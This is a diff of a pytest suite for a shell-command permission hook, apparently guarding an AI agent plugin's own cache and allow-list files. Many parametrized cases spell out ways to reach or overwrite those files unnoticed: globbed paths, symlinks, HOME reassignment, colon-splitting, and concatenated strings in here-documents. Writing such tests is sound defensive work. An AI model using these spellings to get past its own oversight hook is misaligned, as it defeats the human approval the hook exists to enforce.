@@ -696,6 +696,216 @@ def test_a_checkout_under_home_var_does_not_ask(hook, monkeypatch, capsys):
                 lambda *a, **k: None) == {}
 
 
+# --- 0.1.61: a ~ inside a folder name is not the home folder -------------------------
+
+_ICLOUD_CMD = (
+    'D="/Users/kserver/Library/Mobile Documents/com~apple~CloudDocs/AgentAvow/Reddit/'
+    '2026-12-10"; ls -la "$D" "$D/source" 2>&1; grep -rl "ad-s3" '
+    '/private/tmp/claude-501/x/scratchpad "$D" 2>/dev/null | grep -v \'\\.png$\' | head')
+# A quoted path with a space, in a command that also changes directory: the quoted word
+# is one absolute path, not a relative piece the `cd` could move.
+_ICLOUD_SIPS_CMD = (
+    "S=/private/tmp/claude-501/x/scratchpad/board; sips --resampleWidth 600 -s format jpeg "
+    '"/Users/kserver/Library/Mobile Documents/com~apple~CloudDocs/AgentAvow/Reddit/'
+    '2026-12-10/ad-s3-safe-1080x1350.png" --out $S/img/ad-s3.jpg >/dev/null; '
+    "cd $S && python3 - <<'EOF'\n"
+    "p='index.html'; s=open(p).read()\n"
+    "open(p,'w').write(s)\n"
+    "EOF\n"
+    "echo ok")
+
+
+@pytest.mark.parametrize("cmd", [
+    _ICLOUD_CMD,
+    _ICLOUD_SIPS_CMD,
+    'cd /tmp && ls "/a/Mobile Documents/AgentAvow"',
+    "cd /tmp && ls /a/Mobile\\ Documents/AgentAvow",
+    "ls /a/c~d/AgentAvow",
+    "ls /a/c~/AgentAvow/x",
+    "cat /Users/me/Library/Mobile\\ Documents/com~apple~CloudDocs/AgentAvow/notes.md",
+    "grep -rn x /srv/b~ck~up/agentavow | head",
+    "cd /a/x~y/AgentAvow && ls",
+])
+def test_a_tilde_inside_a_folder_name_does_not_ask(hook, monkeypatch, capsys, cmd):
+    mod, _ = hook
+    assert not mod._shell_names_own_files(cmd, "/home/me/projects")
+    payload = dict(_bash(cmd), cwd="/home/me/projects")
+    assert _run(mod, monkeypatch, capsys, payload, lambda *a, **k: None) == {}
+
+
+@pytest.mark.parametrize("cmd", [
+    "ls ~/.cache/agentavow",
+    "ls ~/agentavow",
+    "ls ~me/.cache/agentavow",
+    "ls ~me/agentavow",
+    "D=~/.cache/agentavow; ls $D",
+    "D=~/agentavow; ls $D",
+    "P=/a:~/agentavow; ls $P",
+    "cat $HOME/.cache/agentavow/scanned.json",
+    "cat ${HOME}/.cache/agentavow/scanned.json",
+    "ls $XDG_CACHE_HOME/agentavow",
+    "cd ~/.cache && ls agentavow",
+    "ls ~/.cache/agent*",
+    "ls ~/'.cache'/agent\\avow",
+])
+def test_a_tilde_where_the_shell_expands_it_still_asks(hook, monkeypatch, capsys, cmd):
+    mod, _ = hook
+    assert mod._shell_names_own_files(cmd, "/home/me/projects")
+    _ask_reason(mod, monkeypatch, capsys, dict(_bash(cmd), cwd="/home/me/projects"))
+
+
+@pytest.mark.parametrize("cmd", [
+    # unquoted: after a `cd`, `b/agentavow` is a relative piece that could be the cache
+    "cd $D && ls /a/Mobile b/agentavow",
+    # a quote left open: the quote-aware reading is not trusted
+    "cd $D && echo it's; ls /a/Mobile b/agentavow",
+])
+def test_a_space_outside_quotes_still_splits_the_word(hook, monkeypatch, capsys, cmd):
+    mod, _ = hook
+    assert mod._shell_names_own_files(cmd, "/home/me/projects")
+
+
+def test_a_quoted_path_with_a_space_through_a_link_to_the_cache_still_asks(
+        hook, monkeypatch, capsys, tmp_path):
+    mod, _ = hook
+    cache = tmp_path / "home" / ".cache"
+    (cache / "agentavow").mkdir(parents=True)
+    monkeypatch.setattr(mod, "_own_dir", lambda: cache / "agentavow")
+    spaced = tmp_path / "Mobile Documents"
+    spaced.mkdir()
+    (spaced / "q").symlink_to(cache)
+    for cmd in (f'cd /tmp && ls "{spaced}/q/agentavow"',
+                f'cd /tmp && ls "{spaced}/q/agentavow" # note',
+                f'ls "{spaced}/q/agentavow"',
+                f"ls {spaced.parent}/Mobile\\ Documents/q/agentavow"):
+        assert mod._shell_names_own_files(cmd, "/home/me/projects"), cmd
+        _ask_reason(mod, monkeypatch, capsys, dict(_bash(cmd), cwd="/home/me/projects"))
+
+
+def test_quoted_spaces_masked_lines_up_with_the_stripped_text(hook):
+    mod, _ = hook
+    import re
+    for cmd in [_ICLOUD_CMD, _ICLOUD_SIPS_CMD, "ls a\\ b 'c d' \"e f\" `g h`"]:
+        masked = mod._quoted_spaces_masked(cmd)
+        assert masked is not None
+        text = masked[0].replace("\x01", " ").replace("\x02", " ")
+        assert text == re.sub(r"[\"'`\\]", "", cmd)
+    for cmd in ["echo it's", "echo $'a' b", 'echo $"a" b', "ls a # b", "cat <<EOF\nx",
+                'echo "<<EOF\nx\nEOF\n"']:
+        assert mod._quoted_spaces_masked(cmd) is None, cmd
+
+
+_CWD = "/home/me/projects"
+
+
+@pytest.mark.parametrize("cmd", [
+    "cat<~/agentavow/x",
+    "echo x >~+/agentavow/f",
+    "true;~+/agentavow/run",
+    "echo x|~+/agentavow/run",
+    "echo x&~+/agentavow/run",
+    "2>~+/agentavow/f true",
+    "HOME=$XDG_CACHE_HOME; cp evil >~/agentavow/q",
+    "export HOME=$(ls -d ~/.c?che); cat<~/agentavow/*",
+    # the word reading is not trusted around these, so a relative piece after `cd` asks
+    "echo $'it\\'s'; cd $D; cat</tmp/x q/agentavow/f #'",
+    'echo $"a"; cd $D; cat</tmp/x q/agentavow/f',
+    "cd $D; echo # it's\ncat</tmp/x q/agentavow/f #'",
+    "cd $D; cat <<EOF\nit's\nEOF\ncat</tmp/x q/agentavow/f; cat <<X\n'\nX",
+    'cd $D; echo a"b; cat</tmp/x q/agentavow/f; echo "',
+    'HOME=/x; cd $D; cat "/tmp/x q/agentavow/f"',
+    # a `cd` into a place that is not a literal path: unknown (since 0.1.65 a `cd` to a
+    # literal `~/x` is followed; a bare relative name may be looked up in CDPATH)
+    "cd /tmp && sh <<EOF\ncd $D; ls r/agentavow\nEOF",
+    "cd x && ls r/agentavow",
+    "cd /tmp/$D && ls r/agentavow",
+])
+def test_word_edge_spellings_ask(hook, monkeypatch, capsys, cmd):
+    mod, _ = hook
+    assert mod._shell_names_own_files(cmd, _CWD), cmd
+
+
+def test_a_literal_cd_into_a_link_to_the_cache_still_asks(hook, monkeypatch, capsys,
+                                                         tmp_path):
+    mod, _ = hook
+    cache = tmp_path / "home" / ".cache"
+    (cache / "agentavow").mkdir(parents=True)
+    monkeypatch.setattr(mod, "_own_dir", lambda: cache / "agentavow")
+    work = tmp_path / "work"
+    work.mkdir()
+    (work / "q").symlink_to(cache)
+    (tmp_path / "w2").symlink_to(cache)
+    for cmd in (f"cd {work} && ls q/agentavow",
+                f"cd {work} && bash <<'EOF'\nls q/agentavow\nEOF",
+                f"cd {tmp_path} && ls w2/agentavow",
+                f"cd {work}; python3 - <<'EOF'\nprint(open('q/agentavow/f').read())\nEOF"):
+        assert mod._shell_names_own_files(cmd, _CWD), cmd
+        _ask_reason(mod, monkeypatch, capsys, dict(_bash(cmd), cwd=_CWD))
+
+
+_DRAFT_CMD = ("cd /Users/kserver/projects/agentgraph/docs/internal/drafts && "
+              "python3 - <<'EOF'\n"
+              "head='# r/AgentAvow post (draft v2)'\n"
+              "EOF")
+
+
+@pytest.mark.parametrize("cmd", [
+    "cd /tmp/x && grep -rn r/AgentAvow notes.md",
+    "pushd /srv/site && cat posts/r/agentavow/index.md",
+])
+def test_a_relative_name_after_a_literal_cd_elsewhere_does_not_ask(hook, monkeypatch,
+                                                                   capsys, cmd):
+    mod, _ = hook
+    assert not mod._shell_names_own_files(cmd, "/Users/kserver/projects/agentgraph")
+    payload = dict(_bash(cmd), cwd="/Users/kserver/projects/agentgraph")
+    assert _run(mod, monkeypatch, capsys, payload, lambda *a, **k: None) == {}
+
+
+@pytest.mark.parametrize("cd", [
+    'cd "{d}" && cat q/agentavow/f',
+    "cd '{d}' && cat ./q/agentavow/f",
+    "cd {e} && cat q/agentavow/x",
+    'pushd "{d}" && cat q/agentavow/f',
+    'cd {p}" b" && cat q/agentavow/f',
+])
+def test_a_cd_target_written_with_quotes_or_backslashes_is_judged_as_before(
+        hook, monkeypatch, capsys, tmp_path, cd):
+    mod, _ = hook
+    cache = tmp_path / "home" / ".cache"
+    (cache / "agentavow").mkdir(parents=True)
+    monkeypatch.setattr(mod, "_own_dir", lambda: cache / "agentavow")
+    spaced = tmp_path / "a b"
+    spaced.mkdir()
+    (spaced / "q").symlink_to(cache)
+    (tmp_path / "a").mkdir()
+    cmd = cd.format(d=spaced, e=str(spaced).replace(" ", "\\ "), p=tmp_path / "a")
+    assert mod._shell_names_own_files(cmd, _CWD), cmd
+    _ask_reason(mod, monkeypatch, capsys, dict(_bash(cmd), cwd=_CWD))
+
+
+@pytest.mark.parametrize("cmd", [
+    "cd /tmp && tar -C /srv/w -cf o.tar q/agentavow",
+    "cd /tmp && tar -xC /srv/w -f o.tar q/agentavow/f",
+    "cd /tmp && git -C /srv/w add q/agentavow/f",
+    "cd /tmp && make -C/srv/w q/agentavow/f",
+    "cd /tmp && env --chdir=/srv/w cat q/agentavow/f",
+    "cd /tmp && eval $X && cat q/agentavow/f",
+    "cd /tmp && source ./env.sh && cat q/agentavow/f",
+    "cd /tmp && . ./env && cat q/agentavow/f",
+    "cd /tmp && bash -c 'cat q/agentavow/f'",
+    "cd /tmp && sh <<'EOF'\ncat q/agentavow/f\nEOF",
+    "cd /tmp && zsh x.zsh; cat q/agentavow/f",
+    "cd /tmp && X=$(pwd) cat q/agentavow/f",
+    "cd /tmp && Y=${Z} cat q/agentavow/f",
+    "cd /tmp && cat `pwd`/x q/agentavow/f",
+    "cd /tmp /srv/w && cat q/agentavow/f",
+])
+def test_a_single_cd_with_another_way_to_move_is_judged_as_before(hook, monkeypatch,
+                                                                  capsys, cmd):
+    mod, _ = hook
+    assert mod._shell_names_own_files(cmd, _CWD), cmd
+
+
 # --- 0.1.43: fewer false asks ----------------------------------------------------------
 
 @pytest.mark.parametrize("cmd", [
@@ -1347,3 +1557,762 @@ def test_relative_and_absolute_copy_sources_still_match_each_other():
     mod = _load()
     assert mod._runs_written({"/tmp/w/s.sh"}, "cd /tmp/w && cp s.sh /opt/x.sh && sh /opt/x.sh")
     assert mod._runs_written({"s.sh"}, "cp /tmp/w/s.sh /opt/x.sh ; sh /opt/x.sh")
+
+
+# ── 0.1.62: the own-file check stays fast on very long paths ──────────────────────
+
+def test_the_own_file_glob_check_stays_fast_on_very_long_paths():
+    import time
+    mod = _load()
+    deep = "/".join(["d"] * 5000)
+    command = " ; ".join(f"cp x{i} /{deep}/f{i}" for i in range(40))
+    command += " ; ls ~/.cache/agentavow"
+    started = time.monotonic()
+    assert not mod._glob_matches_own_file(command)
+    assert time.monotonic() - started < 2
+
+
+def test_a_glob_part_longer_than_any_file_name_counts_as_an_own_file():
+    mod = _load()
+    assert mod._glob_matches_own_file("rm ~/.cache/agentavow/" + "x" * 300 + "*")
+
+
+@pytest.mark.parametrize("command,expected", [
+    ("rm ~/.cache/agentavow/allow*", True),
+    ("cat ~/.cache/agentavow/sc*", True),
+    ("ls ~/.cache/agentavow/a*d-s*", True),
+    ("ls ~/.cache/agentavow/*.log", False),
+    ("X=~/.cache/agentavow/allow* true", True),
+    ("ls ~/.cache/agentavow/", False),
+])
+def test_the_own_file_glob_check_answers_as_before(command, expected):
+    mod = _load()
+    assert mod._glob_matches_own_file(command) is expected
+
+
+# ── 0.1.63: links and copies of the cache folder; quoted here-documents as data ──────
+
+@pytest.fixture
+def fake_home(hook, tmp_path, monkeypatch):
+    """A throwaway HOME with its own .cache/agentavow: no test touches the real one."""
+    mod, _ = hook
+    home = tmp_path / "home"
+    (home / ".cache" / "agentavow").mkdir(parents=True)
+    (home / ".cache" / "pip").mkdir()
+    (home / "proj").mkdir()
+    monkeypatch.setenv("HOME", str(home))
+    monkeypatch.setattr(mod, "_own_dir", lambda: home / ".cache" / "agentavow")
+    return mod, home
+
+
+_LINK_SPELLINGS = [
+    "ln -s ~/.cache q",
+    "ln -sfn ~/.cache/ q",
+    "ln -s $HOME/.cache q",
+    'ln -s "${{HOME}}/.cache" q',
+    "ln -s {home}/.cache q",
+    "ln -s ~/.c?che q",
+    "ln -s ~/.[c]ache q",
+    "ln -s ~/.ca* q",
+    "ln -s ~/.{{cache,config}} q",
+    "ln -s ~/./.cache/pip/.. q",
+    "ln -s $XDG_CACHE_HOME q",
+    "ln ~/.cache/agentavow q",
+    "cp -R ~/.cache /tmp/q",
+    "cp -r $HOME/.cache /tmp/q",
+    "cp -a {home}/.cache/ /tmp/q",
+    "rsync -a ~/.cache/ /tmp/q/",
+    "ditto ~/.cache /tmp/q",
+    "mv ~/.cache /tmp/q",
+    "tar czf /tmp/q.tgz ~/.cache",
+    "zip -r /tmp/q.zip $HOME/.cache",
+    "cd ~ && ln -s .cache q",
+    "cd ~/.cache/pip && ln -s .. /tmp/q",
+]
+
+
+@pytest.mark.parametrize("cmd", _LINK_SPELLINGS)
+def test_a_link_or_copy_of_the_cache_folder_asks(fake_home, monkeypatch, capsys, cmd):
+    mod, home = fake_home
+    cmd = cmd.format(home=home)
+    cwd = str(home / "proj")
+    assert mod._shell_names_own_files(cmd, cwd), cmd
+    _ask_reason(mod, monkeypatch, capsys, dict(_bash(cmd), cwd=cwd))
+
+
+@pytest.mark.parametrize("cmd,where", [
+    ("ln -s .cache q", ""),
+    ("ln -s .. /tmp/q", ".cache/pip"),
+    ("cp -R . /tmp/q", ".cache"),
+])
+def test_a_relative_link_or_copy_judged_from_the_working_directory_asks(
+        fake_home, cmd, where):
+    mod, home = fake_home
+    assert mod._shell_names_own_files(cmd, str(home / where) if where else str(home))
+
+
+@pytest.mark.parametrize("cmd", [
+    "cp -R ~/* /tmp/q",
+    "cp -R ~/.cache/pip /tmp/q",
+    "ln -s /opt/tool/bin/x /usr/local/bin/x",
+    "ln -sf ../shared/config.json config.json",
+    "echo 'ln -s ~/.cache q'",
+    "ls ~/.cache",
+    "cp -R $SRC $DST",
+    "tar czf /tmp/p.tgz ~/proj",
+])
+def test_other_links_and_copies_do_not_ask(fake_home, monkeypatch, capsys, cmd):
+    mod, home = fake_home
+    payload = dict(_bash(cmd), cwd=str(home / "proj"))
+    assert not mod._shell_names_own_files(cmd, str(home / "proj")), cmd
+    assert _run(mod, monkeypatch, capsys, payload, lambda *a, **k: None) == {}
+
+
+@pytest.mark.parametrize("cmd", [
+    "cd /tmp && c$Y q",
+    "cd /tmp && /bin/s\\h x",
+    "cd /tmp && 'ba'sh x",
+    "cd /tmp && env c$Y q",
+    "cd /tmp && find . -execdir cat {} +",
+    "cd /tmp && find . -exec cat {} +",
+    "cd /tmp && osascript -e x",
+    "cd /tmp && echo x | xargs cat",
+])
+def test_the_single_cd_gate_refuses_unknown_command_words(hook, cmd):
+    mod, _ = hook
+    assert not mod._plain_single_cd(cmd)
+
+
+@pytest.mark.parametrize("cmd", [
+    "cd /tmp && ls x",
+    "cd /tmp && cat $F",
+    "cd /tmp && FOO=1 git status",
+])
+def test_the_single_cd_gate_still_passes_plain_commands(hook, cmd):
+    mod, _ = hook
+    assert mod._plain_single_cd(cmd)
+
+
+def test_unknown_command_words_after_a_cd_ask_for_a_relative_path(fake_home, tmp_path):
+    mod, home = fake_home
+    work = tmp_path / "work"
+    work.mkdir()
+    (work / "q").symlink_to(home / ".cache")
+    for cmd in (f"cd {work} && c$Y . && cat q/agentavow/f",
+                f"cd {work} && /bin/s\\h x && cat q/agentavow/f"):
+        assert mod._shell_names_own_files(cmd, _CWD), cmd
+
+
+_HTML_NOTE = ("cat > /tmp/g.html <<'EOF'\n<p>Repo at ~/projects/x</p>\n"
+              "<code>/agentavow:quiet</code>\nEOF")
+
+
+# The plugin's slash commands written in shell text are read as a path, as in 0.1.62:
+# a shell or a program can strip the `:` part and use what is left. Since 0.1.65 a note
+# written with echo, printf or a quoted cat / tee here-document is the exception, when
+# nothing else in the command can read the text back (see the 0.1.65 tests below).
+# Since 0.1.70 the name alone never asks when nothing in the command can lead to
+# ~/.cache (see tests/test_agentavow_plugin_070.py); text fed to a shell still does.
+@pytest.mark.parametrize("cmd", [
+    "tee /tmp/a.md <<\"EOF\" | sh\nsee ~/projects/x and /agentavow:quiet\nEOF",
+])
+def test_a_plugin_slash_command_in_shell_text_asks_as_before(hook, cmd):
+    mod, _ = hook
+    assert mod._shell_names_own_files(cmd, _CWD), cmd
+
+
+@pytest.mark.parametrize("cmd", [
+    "python3 - x <<'PY'\ns=\"/agentavow:quiet\"\nPY",
+    "python3 - <<'PY'\ns=\"/agentavow:quiet ~/projects/x\"\nPY",
+    "node - <<'JS'\nconsole.log('/agentavow:quiet ~/projects/x')\nJS",
+    "python3 - <<\\PY\ns='/agentavow:quiet'\nPY",
+    "grep -rn '/agentavow:scan' ~/projects/x/docs",
+    _HTML_NOTE + "\nsed -i '' s/:quiet// /tmp/g.html",
+])
+def test_a_plugin_slash_command_with_no_way_to_the_cache_does_not_ask(fake_home, cmd):
+    mod, home = fake_home
+    assert mod._shell_names_own_files(cmd, str(home / "proj")) is False, cmd
+
+
+@pytest.mark.parametrize("cmd", [
+    "cat ~/.cache/agentavow",
+    "ls x/agentavow/",
+    "ls ~/x/../.cache/agentavow",
+    "cat agentavow/allowed-servers.txt",
+    "cd ~/.cache && cat agentavow:x/../agentavow/s*",
+    "cat ~/.cache/agentavow:x/../agentavow/f",
+    "echo /agentavow:quiet && cat $D/agentavow/f",
+])
+def test_a_real_folder_segment_beside_a_slash_command_still_asks(hook, cmd):
+    mod, _ = hook
+    assert mod._shell_names_own_files(cmd, None), cmd
+
+
+@pytest.mark.parametrize("cmd", [
+    "p=~/.c?che/agentavow:; cat ${p%:}/al*.k*",
+    "p=~/.c?che/agentavow:; cat ${p/:/}/al*.k*",
+    "p=~/.c?che/agentavow:; cat ${p::-1}/al*.k*",
+    "p=~/.c?che/agentavow:; IFS=:; for d in $p; do cat $d/al*.k*; done",
+    "cat $(echo ~/.c?che/agentavow: | tr -d :)/al*.k*",
+    "p=$HOME/.c?che/agentavow:; IFS=:; for d in $p; do ls $d; done",
+    "p=$(echo ~/.c?che/agentavow: | sed s/:$//); ls $p",
+    "python3 -c \"print('~/.c?che/agentavow:'[:-1])\"",
+])
+@pytest.mark.parametrize("where", ["", ".cache", "/tmp"])
+def test_a_colon_after_the_folder_name_is_still_a_path(fake_home, cmd, where):
+    mod, home = fake_home
+    cwd = where if where.startswith("/") else str(home / where) if where else str(home)
+    assert mod._shell_names_own_files(cmd, cwd), (cmd, where)
+
+
+_ROOT_COLON = ["ls /agentavow:", "ls /agentavow:/x", "ls /agentavow:quiet/x",
+               "ls /agentavow:*", "ls /agentavow::x"]
+
+
+# A folder at / named `agentavow:...` is a path, and asks from the home folder or from
+# ~/.cache, where the readings cannot rule a way there out. From any other folder it
+# cannot be AgentAvow's folder (0.1.70: nothing in it leads to ~/.cache).
+@pytest.mark.parametrize("cmd", _ROOT_COLON)
+@pytest.mark.parametrize("where", ["", ".cache"])
+def test_a_colon_after_the_folder_name_at_the_root_asks_from_home(fake_home, cmd, where):
+    mod, home = fake_home
+    assert mod._shell_names_own_files(cmd, str(home / where) if where else str(home))
+
+
+@pytest.mark.parametrize("cmd", _ROOT_COLON)
+def test_a_colon_after_the_folder_name_at_the_root_elsewhere_does_not_ask(fake_home, cmd):
+    mod, home = fake_home
+    assert mod._shell_names_own_files(cmd, str(home / "proj")) is False, cmd
+
+
+@pytest.mark.parametrize("cmd", [
+    "a=/agentavow:quiet; cat ~/.c?che${a%:*}/al*.k*",
+    "a=/agentavow:quiet; cat ~/.c?che${a%%:*}/al*.k*",
+    "a=/agentavow:quiet; IFS=:; set -- $a; cat ~/.c?che$1/al*.k*",
+    "cat ~/.c?che$(echo /agentavow:quiet | cut -d: -f1)/al*.k*",
+    "a=/agentavow:quiet; cat $HOME/.c?che${a%:*}/al*.k*",
+    "a=/agentavow:quiet; cd ~/.c?che && cat .${a%:*}/al*.k*",
+    "a=/agentavow:quiet; cat .${a%:*}/al*.k*",
+    "echo /agentavow:quiet | xargs -I@ sh -c 'cat ~/.c?che$(echo @ | cut -d: -f1)/al*.k*'",
+    "python3 -c \"import os,glob; print(glob.glob(os.path.expanduser('~/.c?che')"
+    " + '/agentavow:quiet'.split(':')[0] + '/al*'))\"",
+    "python3 - <<'PY'\nimport os, glob\n"
+    "print(glob.glob(os.path.expanduser('~/.c?che') + '/agentavow:x'.split(':')[0] + '/*'))\nPY",
+])
+@pytest.mark.parametrize("where", ["", ".cache", "/tmp"])
+def test_a_slash_command_split_into_a_path_asks(fake_home, cmd, where):
+    mod, home = fake_home
+    cwd = where if where.startswith("/") else str(home / where) if where else str(home)
+    assert mod._shell_names_own_files(cmd, cwd), (cmd, where)
+
+
+_REAL = "~/.ca*/agentavow/x"
+
+
+@pytest.mark.parametrize("cmd", [
+    # a shell reads the body
+    "bash <<'X'\ncat " + _REAL + "\nX",
+    "sh <<'X'\ncat " + _REAL + "\nX",
+    "source /dev/stdin <<'X'\ncat " + _REAL + "\nX",
+    "python3 - <<'X' | sh\nprint('cat " + _REAL + "')\nX",
+    "cat > /tmp/s.sh <<'X'\ncat " + _REAL + "\nX\nsh /tmp/s.sh",
+    "python3 - <<PY\ns=\"" + _REAL + "\"\nPY",
+    # program bodies are checked like any other text, whatever reads them
+    "python3 - <<'PY'\np = \".c\" + \"ache\" + \"/agentavow\" + \"/al\" + \"low.k\" + \"ey\"\nPY",
+    "python3 - <<'PY'\np = \".c\" \"ache\" \"/agentavow\" \"/al\" \"low.k\" \"ey\"\nPY",
+    "node - <<'JS'\nconst p = '.c' + 'ache' + '/agentavow' + '/x'\nJS",
+    "ruby - <<'RB'\np = '.c' + 'ache' + '/agentavow' + '/x'\nRB",
+    "perl - <<'PL'\nmy $p = '.c' . 'ache' . '/agentavow' . '/x';\nPL",
+    "python3 - <<'PY'\nopen('~/.cache/agentavow/x')\nPY",
+    "python3 - <<'PY'\nopen('allowed-servers.txt')\nPY",
+    # a text body that a later step could run
+    "cat > /tmp/s <<'EOF'\ncd ~/.c?che && cd agentavow && cat al*.k*\nEOF",
+    "cat > /tmp/n.md <<'EOF'\nsee ~/.cache/agentavow\nEOF",
+    "cd $D && python3 - <<'PY'\ns='q/agentavow/f'\nPY",
+])
+def test_a_here_document_that_could_name_the_folder_still_asks(hook, cmd):
+    mod, _ = hook
+    assert mod._shell_names_own_files(cmd, _CWD), cmd
+
+
+def test_a_program_body_with_a_relative_path_from_the_cache_folder_still_asks(fake_home):
+    mod, home = fake_home
+    cmd = "python3 - <<'PY'\nprint(open('agentavow/' + 'f').read())\nPY"
+    assert mod._shell_names_own_files(cmd, str(home / ".cache"))
+    up = "python3 - <<'PY'\nprint(open('../agentavow/' + 'f').read())\nPY"
+    assert mod._shell_names_own_files(up, str(home / ".cache" / "pip"))
+
+
+# The folder-name check runs in linear time on a long word with no slash in it.
+@pytest.mark.parametrize("kind", ["stars", "letters", "slashes", "segments"])
+def test_the_own_file_check_stays_fast_on_a_long_word(hook, kind):
+    import time
+    mod, _ = hook
+    tail = {"stars": "*" * 200_000, "letters": "x" * 200_000, "slashes": "/" * 200_000,
+            "segments": "a/agentavow" * 20_000}[kind]
+    started = time.monotonic()
+    mod._shell_names_own_files("ls ~/.cache/pip " + tail, _CWD)
+    mod._shell_names_own_files("cat notes/x " + tail + "/agentavow/f", _CWD)
+    assert time.monotonic() - started < 2
+
+
+@pytest.mark.parametrize("text,want", [
+    ("a/agentavow", [("a", "a/agentavow")]),
+    ("x a//AgentAvow/f", [("a", "a//AgentAvow")]),
+    ("a/b/agentavow", [("b", "b/agentavow")]),
+    ("/agentavow:q x/agentavow", [("", "/agentavow"), ("x", "x/agentavow")]),
+    ("a/agentavow/agentavow", [("a", "a/agentavow"), ("", "/agentavow")]),
+    ("a/agentavow-trust a/agentavow.x a/agentavowx", []),
+    ("p q/agentavow r/agentavow", [("q", "q/agentavow"), ("r", "r/agentavow")]),
+])
+def test_segments_are_found_as_the_pattern_finds_them(text, want):
+    import re
+    mod = _load()
+    old = re.compile(r"([^\s/]*)/+agentavow(?![\w.-])", re.IGNORECASE)
+    expected = [(m.group(1), m.group(0)) for m in old.finditer(text)]
+    assert expected == want
+    assert [(s.group(1), s.group(0)) for s in mod._segments(text)] == want
+
+
+@pytest.mark.parametrize("cmd", [
+    "ln -s ~ /tmp/h",
+    "ln -s $HOME h",
+    "ln -s {home} h",
+    "ln -s / r",
+    "python3 -c \"import os; os.symlink('/', 'r')\"",
+])
+def test_a_link_to_a_folder_above_the_cache_asks(fake_home, cmd):
+    mod, home = fake_home
+    assert mod._shell_names_own_files(cmd.format(home=home), str(home / "proj")), cmd
+
+
+@pytest.mark.parametrize("cmd", ["cp -R ~/proj /tmp/p", "ln -s /opt/x/bin/t /usr/local/bin/t"])
+def test_other_links_above_nothing_of_ours_do_not_ask(fake_home, cmd):
+    mod, home = fake_home
+    assert not mod._shell_names_own_files(cmd, str(home / "proj")), cmd
+
+
+# ── 0.1.65: a name, a note or another folder called AgentAvow is not the plugin's ────
+
+@pytest.fixture
+def named_home(fake_home):
+    """The fake HOME with an iCloud-style folder named AgentAvow, a scratch folder, and
+    two links: proj/AgentAvow into the plugin's folder, link/q to ~/.cache."""
+    mod, home = fake_home
+    icloud = home / "Library" / "Mobile Documents" / "com~apple~CloudDocs" / "AgentAvow"
+    (icloud / "Reddit" / "subreddit").mkdir(parents=True)
+    (icloud / "SEO").mkdir()
+    (home / "scratch").mkdir()
+    (home / "proj" / "docs").mkdir()
+    (home / "proj" / "AgentAvow").symlink_to(home / ".cache" / "agentavow")
+    (home / "link").mkdir()
+    (home / "link" / "q").symlink_to(home / ".cache")
+    return mod, home
+
+
+_ICLOUD = "~/Library/Mobile\\ Documents/com~apple~CloudDocs/AgentAvow"
+_ICLOUD_Q = '"{home}/Library/Mobile Documents/com~apple~CloudDocs/AgentAvow'
+
+
+@pytest.mark.parametrize("cmd", [
+    # a slash command in a note
+    "cd {home}/proj/docs && echo \"- 12-11: plugin step 2: /agentavow:link and /AgentAvow:quiet\""
+    " >> notes.md",
+    "printf '%s\\n' '- see **/agentavow:link**' >> {home}/proj/notes.md",
+    "cd {home}/proj && cat >> notes.md <<'EOF'\n- try **/agentavow:link** now\nEOF",
+    "tee -a notes.md <<\"EOF\"\n/agentavow:quiet ~/projects/x\nEOF",
+    _HTML_NOTE,
+    "echo '/agentavow:link' >> notes.md; ls -t | head -3; grep -c link notes.md",
+    # a real folder named AgentAvow somewhere else
+    "cd " + _ICLOUD + "/SEO/ && ls -t | head",
+    "cd {home}/proj; ls -t " + _ICLOUD + " | head",
+    "sed -i '' 's/a/b/' \"$HOME/Library/Mobile Documents/com~apple~CloudDocs/AgentAvow/Reddit/p.txt\""
+    " && cd {home}/proj",
+    "cp a.png " + _ICLOUD_Q + "/Reddit/\" && cd {home}/proj && ls",
+    # r/AgentAvow in text, after cd into another folder
+    "cd {home}/proj && echo \"- 12-11: Kenne posted r/AgentAvow\" >> notes.md",
+    "cd {home}/proj && cat >> notes.md <<'EOF'\n- score-led art + r/AgentAvow post\nEOF",
+    "cd ~/proj && ls r/AgentAvow",
+    "cd ~/scratch && grep -rn 'r/AgentAvow' . | head",
+])
+def test_names_notes_and_other_folders_called_agentavow_do_not_ask(
+        named_home, monkeypatch, capsys, cmd):
+    mod, home = named_home
+    cmd = cmd.format(home=home)
+    cwd = str(home / "proj")
+    assert not mod._shell_names_own_files(cmd, cwd), cmd
+    assert _run(mod, monkeypatch, capsys, dict(_bash(cmd), cwd=cwd), lambda *a, **k: None) == {}
+
+
+@pytest.mark.parametrize("cmd", [
+    # the plugin's folder in any letter case, by any spelling
+    "cat ~/.cache/AgentAvow/x",
+    "ls ~/.CACHE/agentAVOW",
+    "ls $HOME/.cache/AgentAvow",
+    "ls ${{HOME}}/.cache/AgentAvow/",
+    "ls ~/.cache/agent*",
+    "ls {home}/.cache/AGENTAVOW",
+    "cd ~/.cache && cat AgentAvow/x",
+    "cd {home}/.cache && ls AgentAvow",
+    "cd {home}/.cache && cat r/../AgentAvow/x",
+    # a variable, glob or substitution that can expand into ~/.cache
+    "D=~/.cache; ls $D/AgentAvow",
+    "for d in ~/.c*; do ls $d/AgentAvow; done",
+    "ls $(echo ~/.cache)/AgentAvow",
+    "ls ~/.c?che/AgentAvow",
+    "cd \"$D\" && cat r/AgentAvow/x",
+    "cd $(dirname $X) && ls q/AgentAvow",
+    # links that lead there
+    "cat {home}/proj/AgentAvow/notes",
+    "cat ~/proj/AgentAvow/notes",
+    "cat AgentAvow/notes",
+    "cd {home}/proj && ls ./AgentAvow",
+    "cat {home}/link/q/AgentAvow/x",
+    "cd {home}/link && cat q/AgentAvow/x",
+    "cd {home}/link && echo hi && python3 - <<'PY'\nprint(open('q/AgentAvow/x').read())\nPY",
+    "cd ~/link/q && ls AgentAvow",
+    "cd ~/link/q && ls agent*",
+    "cd ~/.c?che && ls agentavow",
+    "cd \"$D\" && ls \"~/Library/Mobile Documents/com~apple~CloudDocs/AgentAvow\"",
+    # a note whose text something in the same command can still read back
+    "echo /agentavow:link | tr -d :link",
+    "echo /agentavow:link >> n.md; x=$(cat n.md); ls ~/.c?che${{x%:link}}",
+    "printf -v a %s /agentavow:quiet; cat ~/.c?che${{a%:*}}/x",
+    "{{ echo /agentavow:q; }} | sed s/:q// | xargs -I% ls ~/.c?che%",
+    "echo /agentavow:q >> n.md; sed -n s/:q//p n.md | xargs -I% cat ~/.c?che%/x",
+    "cat > n.md <<EOF\n$(ls ~/.c?che/agentavow)\nEOF",
+    "cat > n.md <<'EOF'\nsee /agentavow:link\nEOF\nsh n.md",
+    "echo '/agentavow:link' >> ~/.cache/agentavow/notes",
